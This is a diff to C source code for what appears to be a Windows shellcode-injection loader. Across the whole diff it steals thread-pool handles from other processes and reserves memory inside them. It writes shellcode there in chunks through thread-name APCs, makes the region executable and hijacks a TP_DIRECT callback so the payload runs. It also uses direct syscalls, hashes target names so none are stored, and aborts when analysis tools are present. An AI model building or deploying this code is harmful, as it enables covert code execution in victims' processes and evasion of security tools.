@@ -41,12 +41,14 @@ static BOOL WlCatW(IN OUT PWSTR* ppwszDst, IN OUT PSIZE_T pcchLeft, IN PCWSTR pw
 //
 // Pointer past the last L'\\' of a path (or the path itself when it has no separator).
 //
+#if WL_AUTOSTART
 static PWSTR WlBaseNameW(IN PWSTR pwszPath)
 {
     PWSTR   pwszSlash = wcsrchr(pwszPath, L'\\');
 
     return pwszSlash ? pwszSlash + 1 : pwszPath;
 }
+#endif
 
 
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
@@ -342,11 +344,12 @@ static BOOL FindPoolObjectInTargetPool(IN HANDLE hProcess, IN PVOID pTpPoolVA)
 //
 // FindTpInjectTargetProcess helper.
 // 
-// Scan a cached SystemExtendedHandleInformation buffer for the first handle in dwTargetPid whose
-// kernel type index matches usTypeIndex, and duplicate it into our own process with OBJ_INHERIT
-// so it can chain through PS_ATTRIBUTE_HANDLE_LIST down to the Writer (and then on to Flipper).
+// Scan a cached SystemExtendedHandleInformation buffer, from entry *puNextIndex on, for the first handle in
+// dwTargetPid whose kernel type index matches usTypeIndex, and duplicate it into our own process with OBJ_INHERIT
+// so it can chain through PS_ATTRIBUTE_HANDLE_LIST down to the Writer (and then on to Flipper). *puNextIndex
+// leaves at the entry after that handle's, so a later call with the same cursor gets the next one.
 //
-static HANDLE StealHandleOfIndexType(IN PSYSTEM_HANDLE_INFORMATION_EX pHandles, IN HANDLE hTargetProcess, IN DWORD dwTargetPid, IN USHORT usTypeIndex)
+static HANDLE StealHandleOfIndexType(IN PSYSTEM_HANDLE_INFORMATION_EX pHandles, IN HANDLE hTargetProcess, IN DWORD dwTargetPid, IN USHORT usTypeIndex, IN OUT PULONG_PTR puNextIndex)
 {
     PSYSTEM_HANDLE_TABLE_ENTRY_INFO_EX  pEntry      = NULL;
     HANDLE                              hStolen     = NULL;
@@ -355,7 +358,7 @@ static HANDLE StealHandleOfIndexType(IN PSYSTEM_HANDLE_INFORMATION_EX pHandles, 
     if (!pHandles || !hTargetProcess || !dwTargetPid)
         return NULL;
 
-    for (ULONG_PTR i = 0; i < pHandles->NumberOfHandles; i++)
+    for (ULONG_PTR i = *puNextIndex; i < pHandles->NumberOfHandles; i++)
     {
         pEntry = &pHandles->Handles[i];
 
@@ -364,6 +367,8 @@ static HANDLE StealHandleOfIndexType(IN PSYSTEM_HANDLE_INFORMATION_EX pHandles, 
 
         if (pEntry->ObjectTypeIndex != usTypeIndex)
             continue;
+
+        *puNextIndex = i + 1;                                                  // a later call starts past this handle, usable or not
 
         INITIALIZE_SYSCALL(g_Syscalls.ntDuplicateObject);
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(
@@ -402,6 +407,8 @@ static BOOL WlQueryTypeIndexes(OUT PUSHORT pusWorkerFactory, OUT PUSHORT pusIoCo
     HANDLE                          hIoCompletion       = NULL;
     HANDLE                          hWorkerFactory      = NULL;
     DWORD                           dwSelfPid           = NtCurrentProcessId();
+    USHORT                          usWorkerFactory     = 0,
+                                    usIoCompletion      = 0;
     NTSTATUS                        ntStatus            = STATUS_UNSUCCESSFUL;
     BOOL                            bResult             = FALSE;
 
@@ -426,17 +433,24 @@ static BOOL WlQueryTypeIndexes(OUT PUSHORT pusWorkerFactory, OUT PUSHORT pusIoCo
                 continue;
 
             if (pEntry->HandleValue == (ULONG_PTR)hWorkerFactory)
-                *pusWorkerFactory = pEntry->ObjectTypeIndex;
+                usWorkerFactory = pEntry->ObjectTypeIndex;
             else if (pEntry->HandleValue == (ULONG_PTR)hIoCompletion)
-                *pusIoCompletion = pEntry->ObjectTypeIndex;
+                usIoCompletion = pEntry->ObjectTypeIndex;
         }
 
-        bResult = (*pusWorkerFactory && *pusIoCompletion) ? TRUE : FALSE;
+        // The caller's defaults survive an answer that is only half there
+        if (usWorkerFactory && usIoCompletion)
+        {
+            *pusWorkerFactory = usWorkerFactory;
+            *pusIoCompletion  = usIoCompletion;
+            bResult = TRUE;
+        }
     }
 
     if (!bResult)
     {
-        DBG("[!] Object Type Index Resolution Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        DBG("[!] Object Type Index Resolution Failed With Error: 0x%.8X%s", (UINT)(ntStatus),
+            NT_SUCCESS(ntStatus) ? " (our own two handles were not both found in the table)" : "");
     }
 
     if (hWorkerFactory)
@@ -669,6 +683,7 @@ static BOOL FindTpInjectTargetProcess(VOID)
                             hStolenIoCompletion     = NULL;
         DWORD               dwCurrentPid            = (DWORD)(ULONG_PTR)pCurrentProcInfo->UniqueProcessId;
         PWSTR               pwszBase                = NULL;
+        WCHAR               wzBase[MAX_PATH]        = { 0 };
         UINT32              uNameHash               = 0;
         BOOL                bHasParkedWorker        = FALSE;
         OBJECT_ATTRIBUTES   ObjAttr                 = { 0 };
@@ -678,6 +693,8 @@ static BOOL FindTpInjectTargetProcess(VOID)
         PVOID               pTpPoolVA               = NULL;
         DWORD               dwFactoryPid            = 0x00;
         PVOID               pFactoryStartRoutine    = NULL;
+        ULONG_PTR           ulFactoryIdx          = 0x00,         // snapshot cursors: StealHandleOfIndexType moves one past each handle it hands out
+                            ulIoCompletionIdx     = 0x00;
 
 #define MAX_PARKED_TIDS_PER_PROCESS 64
         HANDLE              hParkedTids[MAX_PARKED_TIDS_PER_PROCESS]    = { 0 };
@@ -690,11 +707,18 @@ static BOOL FindTpInjectTargetProcess(VOID)
 
         // Selection rules (--target / --exclude). The base image name is hashed (CRC32b,
         // case-insensitive, seeded) and compared against the generated lists, so no target name is stored.
-        if (!pCurrentProcInfo->ImageName.Buffer)
+        // The base name is copied out of the counted ImageName, which may be a whole path
+        if (!(pwszBase = WlImageBaseName(&pCurrentProcInfo->ImageName, wzBase, ARRAYSIZE(wzBase))))
             goto _NEXT_PROCESS;
 
-        pwszBase  = WlBaseNameW(pCurrentProcInfo->ImageName.Buffer);
         uNameHash = HashIStringW(pwszBase);
+
+        // The analysis-tool rule comes first: the --target / --exclude filters must not skip it
+        if (WL_SANDBOX_CHECKS && WlHashInList(WL_TOOL_HASHES, WL_TOOL_HASH_COUNT, uNameHash))
+        {
+            DBG("[!] Analysis Tool Present: %ls", pwszBase);
+            goto _END_OF_FUNC;
+        }
 
         if (WL_TARGET_COUNT && !WlHashInList(WL_TARGET_HASHES, WL_TARGET_COUNT, uNameHash))
             goto _NEXT_PROCESS;
@@ -709,12 +733,6 @@ static BOOL FindTpInjectTargetProcess(VOID)
         // --interactive rule 1: only processes of the loader's own logon session
         if (WL_INTERACTIVE && pCurrentProcInfo->SessionId != NtCurrentPeb()->SessionId)
             goto _NEXT_PROCESS;
-
-        if (WL_SANDBOX_CHECKS && WlHashInList(WL_TOOL_HASHES, WL_TOOL_HASH_COUNT, uNameHash))
-        {
-            DBG("[!] Analysis Tool Present: %ls", pwszBase);
-            goto _END_OF_FUNC;
-        }
 
         // Collect every WrQueue-parked TID in this process. We can't tell a Win32 TPP
         // worker from a non-TPP KQUEUE waiter at snapshot time (see the comment on IsThreadTppWorker),
@@ -764,10 +782,11 @@ static BOOL FindTpInjectTargetProcess(VOID)
         }
 
 #if WL_INTERACTIVE
-        // --interactive rule 2: outside any app container, medium integrity or above
+        // --interactive rule 2: outside any app container, and at exactly medium integrity
         if (!WlCanShowUi(hCandidateProcess))
         {
-            DBG("[-] %ls (PID:%lu) Dropped: No Desktop Access (App Container Or Low Integrity)", pwszBase, dwCurrentPid);
+            DBG("[-] %ls (PID:%lu) Dropped: Not A Medium-Integrity Desktop Process (App Container, Or Another Integrity Level)",
+                pwszBase, dwCurrentPid);
             goto _CLOSE_PROC_AND_CONTINUE;
         }
 #endif
@@ -781,19 +800,25 @@ static BOOL FindTpInjectTargetProcess(VOID)
             goto _CLOSE_PROC_AND_CONTINUE;
         }
 
-        // Steal a TpWorkerFactory handle so we can fetch the TP_POOL VA
-        if (!(hStolenWorkerFactory = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, usWorkerFactoryType)))
+        // Steal a TpWorkerFactory handle so we can fetch the TP_POOL VA. A snapshot entry can be stale by now and
+        // duplicate an object of another type: that handle fails the query, and the next one is tried.
+        while (TRUE)
         {
-            DBG("[!] StealHandleOfIndexType Found No Duplicatable TpWorkerFactory Handle For %ls (PID:%lu)", pwszBase, dwCurrentPid);
-            goto _CLOSE_PROC_AND_CONTINUE;
-        }
+            if (!(hStolenWorkerFactory = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, usWorkerFactoryType, &ulFactoryIdx)))
+            {
+                DBG("[!] No Usable TpWorkerFactory Handle Left For %ls (PID:%lu)", pwszBase, dwCurrentPid);
+                goto _CLOSE_PROC_AND_CONTINUE;
+            }
 
-        if (!QueryWorkerFactoryStartParameter(hStolenWorkerFactory, &pTpPoolVA, &dwFactoryPid, &pFactoryStartRoutine) ||
-            dwFactoryPid != dwCurrentPid || !pFactoryStartRoutine)
-        {
-            DBG("[!] QueryWorkerFactoryStartParameter Failed For %ls (PID:%lu, TP_POOL=0x%p, FactoryPid=%lu, StartRoutine=0x%p)",
-                pwszBase, dwCurrentPid, pTpPoolVA, dwFactoryPid, pFactoryStartRoutine);
-            goto _CLOSE_FACTORY_AND_CONTINUE;
+            if (QueryWorkerFactoryStartParameter(hStolenWorkerFactory, &pTpPoolVA, &dwFactoryPid, &pFactoryStartRoutine) &&
+                dwFactoryPid == dwCurrentPid && pFactoryStartRoutine)
+                break;
+
+            DBG("[-] %ls (PID:%lu): WorkerFactory Handle 0x%p Not Usable, Trying The Next One", pwszBase, dwCurrentPid, hStolenWorkerFactory);
+
+            INITIALIZE_SYSCALL(g_Syscalls.ntClose);
+            (VOID)INVOKE_SYSCALL(hStolenWorkerFactory);
+            hStolenWorkerFactory = NULL;
         }
 
         // Factory served its purpose; close it before walking the pool.
@@ -811,7 +836,7 @@ static BOOL FindTpInjectTargetProcess(VOID)
         }
 
         // Need an IoCompletion handle to fire the completion packet in the Flipper.
-        if (!(hStolenIoCompletion = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, usIoCompletionType)))
+        if (!(hStolenIoCompletion = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, usIoCompletionType, &ulIoCompletionIdx)))
         {
             DBG("[!] StealHandleOfIndexType Found No Duplicatable IoCompletion Handle For %ls (PID:%lu)", pwszBase, dwCurrentPid);
             goto _CLOSE_PROC_AND_CONTINUE;
@@ -831,7 +856,7 @@ static BOOL FindTpInjectTargetProcess(VOID)
             for (uTidIdx = 0; uTidIdx < uParkedTidCount; uTidIdx++)
             {
                 InitializeObjectAttributes(&ObjAttr, NULL, OBJ_INHERIT, NULL, NULL);
-                ClientId.UniqueProcess = NULL;
+                ClientId.UniqueProcess = pCurrentProcInfo->UniqueProcessId;    // a TID reused by another process must not open
                 ClientId.UniqueThread  = hParkedTids[uTidIdx];
 
                 INITIALIZE_SYSCALL(g_Syscalls.ntOpenThread);
@@ -904,13 +929,6 @@ static BOOL FindTpInjectTargetProcess(VOID)
         bResult = TRUE;
         goto _END_OF_FUNC;
 
-_CLOSE_FACTORY_AND_CONTINUE:
-        if (hStolenWorkerFactory)
-        {
-            INITIALIZE_SYSCALL(g_Syscalls.ntClose);
-            (VOID)INVOKE_SYSCALL(hStolenWorkerFactory);
-            hStolenWorkerFactory = NULL;
-        }
 _CLOSE_PROC_AND_CONTINUE:
         if (hCandidateProcess)
         {
@@ -987,8 +1005,9 @@ static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG 
             if (!NT_SUCCESS(ntStatus))
                 break;
 
-            // Candidate is unsuitable if any chunk in range is not free
-            if (MbiRegion.State != MEM_FREE)
+            // Candidate is unsuitable if any chunk in range is not free, or the free hole ends before the chunk does
+            if (MbiRegion.State != MEM_FREE ||
+                (ULONG_PTR)MbiRegion.BaseAddress + MbiRegion.RegionSize < uAddress + uGranularity)
                 break;
 
             uFreeCount++;
@@ -1007,11 +1026,33 @@ static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG 
 }
 
 //
+// Take back what AllocateVirtualMemory reserved for uLength bytes at pBaseAddress: one MEM_RELEASE per
+// granularity region, each was reserved on its own. The committed pages go with them, plaintext included.
+//
+static VOID FreeVirtualMemory(IN HANDLE hProcess, IN PVOID pBaseAddress, IN ULONG uLength)
+{
+    WL_SYSTEM_BASIC_INFORMATION     BasicInfo           = { 0 };
+
+    if (!hProcess || !pBaseAddress || !uLength || !WlQueryBasicInfo(&BasicInfo))
+        return;
+
+    for (ULONG ulIdx = 0; ulIdx <= uLength / BasicInfo.AllocationGranularity; ulIdx++)
+    {
+        PVOID   pRegion = (PVOID)((ULONG_PTR)pBaseAddress + (ULONG_PTR)ulIdx * BasicInfo.AllocationGranularity);
+        SIZE_T  cbFree  = 0;
+
+        INITIALIZE_SYSCALL(g_Syscalls.ntFreeVirtualMemory);
+        (VOID)INVOKE_SYSCALL(hProcess, &pRegion, &cbFree, (ULONG_PTR)MEM_RELEASE);
+    }
+}
+
+//
 // Reserve each granularity-sized region at the base returned by FindSuitableAddress
 // as PAGE_NOACCESS, then commit each page inside it individually with the requested
 // protection. Granularity-based allocation keeps the payload region at a predictable
 // address and lets us shape the commit pattern per page (sequential, or shuffled when
-// WL_PAGE_ORDER_RANDOM is on).
+// WL_PAGE_ORDER_RANDOM is on). When every candidate address is taken already, the kernel
+// places the regions instead, in one reservation.
 //
 static PVOID AllocateVirtualMemory(IN HANDLE hProcess, IN ULONG uLength, IN ULONG uProtection)
 {
@@ -1025,6 +1066,7 @@ static PVOID AllocateVirtualMemory(IN HANDLE hProcess, IN ULONG uLength, IN ULON
     ULONG                           uOrder[256]         = { 0 };
     WL_SYSTEM_BASIC_INFORMATION     BasicInfo           = { 0 };
     NTSTATUS                        ntStatus            = STATUS_SUCCESS;
+    BOOL                            bKernelChosen       = FALSE;
 
     if (!hProcess || !uLength || !uProtection)
         return NULL;
@@ -1051,26 +1093,42 @@ static PVOID AllocateVirtualMemory(IN HANDLE hProcess, IN ULONG uLength, IN ULON
     }
 #endif
 
-    // Find a suitable base address, receiving the granularity count to avoid recomputing it
-    if (!(pBaseAddress = FindSuitableAddress(hProcess, uLength, BasicInfo.AllocationGranularity, &uGranularityCount)))
-        return NULL;
+    // Find a suitable base address among the candidates, receiving the granularity count to avoid recomputing it
+    pBaseAddress  = FindSuitableAddress(hProcess, uLength, BasicInfo.AllocationGranularity, &uGranularityCount);
+    bKernelChosen = pBaseAddress ? FALSE : TRUE;
+
+    if (bKernelChosen)
+    {
+        // Every candidate is taken: a target that received the payload once per candidate keeps every region.
+        // The kernel then places the regions, in one reservation; the commit pattern below stays as it is.
+        DBG("[i] All %lu Candidate Addresses Are Taken In The Target: The Kernel Places The Region", (ULONG)WL_ALLOC_CANDIDATE_COUNT);
+    }
 
     uGranularityAlloc = (ULONG_PTR)pBaseAddress;
 
     // Reserve each granularity-sized region, then commit its individual pages
     for (ULONG ulIdx = 0; ulIdx < uGranularityCount; ulIdx++)
     {
-        // Reserve the granularity-sized region as PAGE_NOACCESS
-        pTmpAddress = (PVOID)uGranularityAlloc;
-        sTmpSize    = (SIZE_T)BasicInfo.AllocationGranularity;
-
-        // Run NtAllocateVirtualMemory
-        INITIALIZE_SYSCALL(g_Syscalls.ntAllocateVirtualMemory);
-        ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, &pTmpAddress, 0, &sTmpSize, MEM_RESERVE, PAGE_NOACCESS);
-        if (!NT_SUCCESS(ntStatus))
+        // One reservation covers every region when the kernel placed them; otherwise each region is reserved on its own
+        if (!bKernelChosen || ulIdx == 0)
         {
-            DBG("[!] NtAllocateVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
-            return NULL;
+            // Reserve as PAGE_NOACCESS: one granularity-sized region, or all of them at once
+            pTmpAddress = (PVOID)uGranularityAlloc;                  // NULL asks for the kernel's choice
+            sTmpSize    = (SIZE_T)BasicInfo.AllocationGranularity * (bKernelChosen ? uGranularityCount : 1);
+
+            // Run NtAllocateVirtualMemory
+            INITIALIZE_SYSCALL(g_Syscalls.ntAllocateVirtualMemory);
+            ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, &pTmpAddress, 0, &sTmpSize, MEM_RESERVE, PAGE_NOACCESS);
+            if (!NT_SUCCESS(ntStatus))
+            {
+                DBG("[!] NtAllocateVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+                // Only the regions reserved so far are ours: the target may have taken this one since the query
+                FreeVirtualMemory(hProcess, pBaseAddress, ulIdx ? (ulIdx - 1) * BasicInfo.AllocationGranularity + 1 : 0);
+                return NULL;
+            }
+
+            if (bKernelChosen)
+                uGranularityAlloc = (ULONG_PTR)(pBaseAddress = pTmpAddress);
         }
 
         DBG("[+] Reserved Granularity Region %lu/%lu: 0x%p", ulIdx + 1, uGranularityCount, (PVOID)uGranularityAlloc);
@@ -1088,6 +1146,7 @@ static PVOID AllocateVirtualMemory(IN HANDLE hProcess, IN ULONG uLength, IN ULON
             if (!NT_SUCCESS(ntStatus))
             {
                 DBG("[!] NtAllocateVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+                FreeVirtualMemory(hProcess, pBaseAddress, ulIdx * BasicInfo.AllocationGranularity + 1);
                 return NULL;
             }
         }
@@ -1213,7 +1272,7 @@ static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLi
         NULL,                                                                   // ProcessObjectAttributes
         NULL,                                                                   // ThreadObjectAttributes
         (uInheritHandleCount > 0) ? PROCESS_CREATE_FLAGS_INHERIT_HANDLES : 0,   // ProcessFlags
-        0,                                                                      // ThreadFlags
+        (ULONG_PTR)0,                                                           // ThreadFlags
         pProcParams,                                                            // ProcessParameters
         &psCreateInfo,                                                          // CreateInfo
         pAttrList                                                               // AttributeList
@@ -1254,7 +1313,7 @@ _END_OF_FUNC:
 
 #pragma region TNC Delivery
 
-static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, IN PVOID pAllocatedAddress, IN PBYTE pShellcodeBuffer, IN ULONG uShellcodeSize, IN BOOL bExecuteShellcode)
+static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, IN PVOID pAllocatedAddress, IN PBYTE pShellcodeBuffer, IN ULONG uShellcodeSize, IN BOOL bExecuteShellcode, OUT PBOOL pbKeepRegion)
 {
     NTSTATUS                    ntStatus            = STATUS_SUCCESS;
 #ifdef PEB_SCRATCH_SLOT_OFFSET
@@ -1279,9 +1338,13 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
                                 uApcs               = 0x00,
                                 uRetLen             = 0x00;
     BOOL                        bResult             = FALSE;
+    BOOL                        bCopyPending        = FALSE;         // a copy APC may still be queued in the target thread
+    BOOL                        bEventApcQueued     = FALSE;         // an NtSetEvent(hRemoteEvent) APC may still be queued there
 
-    if (!hProcess || !hThread || !pAllocatedAddress || !pShellcodeBuffer || !uShellcodeSize)
+    if (!hProcess || !hThread || !pAllocatedAddress || !pShellcodeBuffer || !uShellcodeSize || !pbKeepRegion)
         return FALSE;
+
+    *pbKeepRegion = FALSE;
 
 
 #ifdef PEB_SCRATCH_SLOT_OFFSET
@@ -1429,6 +1492,9 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     //   9. (APC #5)    [RtlFreeHeap(targetHeap, 0, heapPtr)]       : Free the target-side copy
     //   10.            NtAlertThread                               : Drain APCs #4-#5 before next iteration
     //
+    // After the last chunk one more NtSetEvent APC and wait (APCs are FIFO) confirms that its copy and free APCs
+    // have run: the region is complete when the Writer returns, before the Flipper makes it non-writable.
+    //
     while (uOffset < uShellcodeSize)
     {
         ULONG uRemaining = uShellcodeSize - uOffset;
@@ -1512,6 +1578,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         }
 
         uApcs += 3;
+        bEventApcQueued = TRUE;                                                 // APC #3 carries hRemoteEvent
 
         /*
         // Drain APCs #1-#3. NtAlertThread wakes the target's alertable wait with STATUS_ALERTED,
@@ -1541,12 +1608,22 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
             goto _END_OF_FUNC;
         }
 
+        // FIFO: the previous chunk's copy and free APCs ran before this event
+        bCopyPending = FALSE;
+        bEventApcQueued = FALSE;                                                // the event fired, so APC #3 has run
+
         // Read the scratch slot, heap pointer is guaranteed to be there now
         INITIALIZE_SYSCALL(g_Syscalls.ntReadVirtualMemory);
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, pScratchSlot, &pHeapInTgt, (ULONG_PTR)sizeof(PVOID), &cbBytesIO);
-        if (!NT_SUCCESS(ntStatus) || !pHeapInTgt)
+        if (!NT_SUCCESS(ntStatus))
         {
             DBG("[!] NtReadVirtualMemory [@ Offset %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
+            goto _END_OF_FUNC;
+        }
+
+        if (!pHeapInTgt)
+        {
+            DBG("[!] No Heap Pointer In The Target's Scratch Slot [@ Offset %lu]", uOffset);     // GetThreadDescription left nothing
             goto _END_OF_FUNC;
         }
 
@@ -1568,6 +1645,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         }
 
         uApcs++;
+        bCopyPending = TRUE;
 
         // APC #5: RtlFreeHeap(hTargetHeap, 0, pHeapInTgt) frees the copy GetThreadDescription allocated in the
         // target (in-target heap residue). FIFO ordering runs it after the RtlMoveMemory above.
@@ -1601,16 +1679,33 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         uOffset += uChunk;
     }
 
-    // Clear thread name, so that we don't leave shellcode in ETHREAD->ThreadName 
-    INITIALIZE_SYSCALL(g_Syscalls.ntSetInformationThread);
-    (VOID)INVOKE_SYSCALL(hThread, (ULONG_PTR)ThreadNameInformation, &usEmpty, (ULONG_PTR)sizeof(UNICODE_STRING));
-
-    /*
-    // Close the target-side event handle via an in-target APC 
+    // The copy and free APCs of the last chunk are only queued so far: one more NtSetEvent APC follows them
+    // (FIFO), and the wait on it ends when they have run
     INITIALIZE_SYSCALL(g_Syscalls.ntQueueApcThread);
-    (VOID)INVOKE_SYSCALL(hThread, g_WinAPIs.pNtClose, hRemoteEvent, NULL, NULL);
-    hRemoteEvent = NULL;  
-    */
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(hThread, g_WinAPIs.pNtSetEvent, hRemoteEvent, NULL, NULL);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] NtQueueApcThread [Final NtSetEvent] Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+    bEventApcQueued = TRUE;
+
+    liTimeout.QuadPart = -((LONGLONG)TNC_WAIT_TIMEOUT_MS * 10000LL);
+    INITIALIZE_SYSCALL(g_Syscalls.ntWaitForSingleObject);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(hLocalEvent, (ULONG_PTR)FALSE, &liTimeout);
+    if (ntStatus == STATUS_TIMEOUT)
+    {
+        DBG("[!] NtWaitForSingleObject Timed Out [Final Chunk]. Target Thread Didn't Drain APCs in %ums", TNC_WAIT_TIMEOUT_MS);
+        goto _END_OF_FUNC;
+    }
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] NtWaitForSingleObject Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        goto _END_OF_FUNC;
+    }
+
+    bCopyPending = FALSE;
+    bEventApcQueued = FALSE;
 
     DBG("[*] All Chunks Written: %lu Bytes In %lu Chunks @ 0x%p (%lu APCs Dispatched)", uShellcodeSize, uChunks, pAllocatedAddress, uApcs);
 
@@ -1636,6 +1731,18 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     }
 
 _END_OF_FUNC:
+    // Every exit: no chunk stays the thread's name, and the target's event handle is closed - unless an NtSetEvent APC
+    // that carries it is still queued: closed then, its late delivery would signal whatever the target has since
+    // opened at that handle value
+    INITIALIZE_SYSCALL(g_Syscalls.ntSetInformationThread);
+    (VOID)INVOKE_SYSCALL(hThread, (ULONG_PTR)ThreadNameInformation, &usEmpty, (ULONG_PTR)sizeof(UNICODE_STRING));
+
+    if (hRemoteEvent && !bEventApcQueued)
+    {
+        INITIALIZE_SYSCALL(g_Syscalls.ntDuplicateObject);
+        (VOID)INVOKE_SYSCALL(hProcess, hRemoteEvent, NULL, NULL, (ULONG_PTR)0, (ULONG_PTR)0, (ULONG_PTR)WL_DUPLICATE_CLOSE_SOURCE);
+    }
+
     if (pPadding)
         WlFreeLocal(pPadding, MAX_THREAD_NAME_LEN + sizeof(WCHAR));      // wipes the last chunk copy
 
@@ -1645,6 +1752,7 @@ _END_OF_FUNC:
         (VOID)INVOKE_SYSCALL(hLocalEvent);
     }
 
+    *pbKeepRegion = bCopyPending;
     return bResult;
 }
 
@@ -1692,19 +1800,42 @@ static VOID EmitRestoreStub(OUT PBYTE pStub, IN PVOID pOriginalCallback, IN PVOI
 }
 
 //
+// Queue the restore APC on the target thread, behind every APC it still holds: the stub's data slot holds the
+// original Callback value, and the same thread copies it back. Then alert the thread so that both are delivered.
+//
+static VOID QueueRestoreCallbackApc(IN PVOID pAllocatedAddress)
+{
+    NTSTATUS    ntStatus    = STATUS_SUCCESS;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntQueueApcThread);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(g_tpInjectTarget.hThread, g_WinAPIs.pRtlMoveMemory,
+        g_tpInjectTarget.pTpDirectCallbackVA,                                   // Destination
+        (PVOID)((ULONG_PTR)pAllocatedAddress + WL_STUB_DATA_OFFSET),            // Source: the original Callback value
+        (PVOID)(ULONG_PTR)sizeof(ULONG_PTR)                                     // Length
+    );
+    if (NT_SUCCESS(ntStatus))
+    {
+        INITIALIZE_SYSCALL(g_Syscalls.ntAlertThread);
+        (VOID)INVOKE_SYSCALL(g_tpInjectTarget.hThread);
+    }
+}
+
+//
 // Flipper's job:
 //
-//   1. Queue an in-target RtlMoveMemory APC that copies the pre-planted
+//   1. Flip the payload region from PAGE_READWRITE to PAGE_EXECUTE_READ
+//      via NtProtectVirtualMemory (RW -> RX, the JIT/OS-loader pattern). The loader never creates or
+//      executes from RWX memory. First of all: nothing may point into the region before it is executable,
+//      and a failed flip leaves nothing armed behind.
+//
+//   2. Queue an in-target RtlMoveMemory APC that copies the pre-planted
 //      Callback value from (pAllocatedAddress + cbSize - 8) into
 //      g_tpInjectTarget.pTpDirectCallbackVA.
 //
-//   2. Flip the payload region from PAGE_READWRITE to PAGE_EXECUTE_READ
-//      via NtProtectVirtualMemory (RW -> RX, the JIT/OS-loader pattern). The loader never creates or
-//      executes from RWX memory.
-//
 //   3. NtAlertThread drains the queued APC through the target's alertable
-//      wait (NtWaitForWorkViaWorkerFactory), so TP_DIRECT.Callback is
-//      patched before the completion packet gets dispatched.
+//      wait (NtWaitForWorkViaWorkerFactory), and TP_DIRECT.Callback is read
+//      back until it holds the restore stub's entry: a completion packet is never fired while the
+//      original Callback is still in place.
 //
 //   4. NtSetIoCompletion fires one packet on the stolen IoCompletion handle
 //      with KeyContext = &TP_DIRECT. The parked pool worker dequeues, reads
@@ -1715,20 +1846,48 @@ static VOID EmitRestoreStub(OUT PBYTE pStub, IN PVOID pOriginalCallback, IN PVOI
 // final 'ret' lands back in TppWorkerThread's dispatch loop, and the thread
 // re-enters its wait.
 //
-static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
+// *pbKeepRegion is TRUE when something in the target still refers to the region (a delivered patch, or a
+// patch APC that could not be taken back): the caller must not release it then.
+//
+static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize, OUT PBOOL pbKeepRegion)
 {
     NTSTATUS    ntStatus    = STATUS_SUCCESS;
     PVOID       pFlipAddr   = pAllocatedAddress;
     SIZE_T      cbFlipSize  = cbSize;
     ULONG       uOldProt    = 0x00;
+    ULONGLONG   ullCallback = 0;
+    BOOL        bPatched    = FALSE;
 
     if (!g_tpInjectTarget.hProcess || !g_tpInjectTarget.hThread || !g_tpInjectTarget.hIoCompletion ||
         !g_tpInjectTarget.pTpDirectVA || !g_tpInjectTarget.pTpDirectCallbackVA ||
-        !pAllocatedAddress || !cbSize)
+        !pAllocatedAddress || !cbSize || !pbKeepRegion)
         return FALSE;
 
+    *pbKeepRegion = FALSE;
+
+    // The object was found a moment ago: its Callback must still be the one the restore stub puts back
+    if (!ReadRemoteQword(g_tpInjectTarget.hProcess, g_tpInjectTarget.pTpDirectCallbackVA, &ullCallback) ||
+        ullCallback != (ULONGLONG)(ULONG_PTR)g_tpInjectTarget.pOriginalCallback)
+    {
+        DBG("[!] TP_DIRECT.Callback Is No Longer The Original One - The Object Changed Or Went Away");
+        return FALSE;
+    }
+
     //
-    // (1) Queue the Callback-patch APC.
+    // (1) Flip the payload region to RX. The restore stub + payload both execute from here.
+    //
+    INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(g_tpInjectTarget.hProcess, &pFlipAddr, &cbFlipSize, PAGE_EXECUTE_READ, &uOldProt);
+    if (!NT_SUCCESS(ntStatus))
+    {
+        DBG("[!] NtProtectVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        return FALSE;
+    }
+
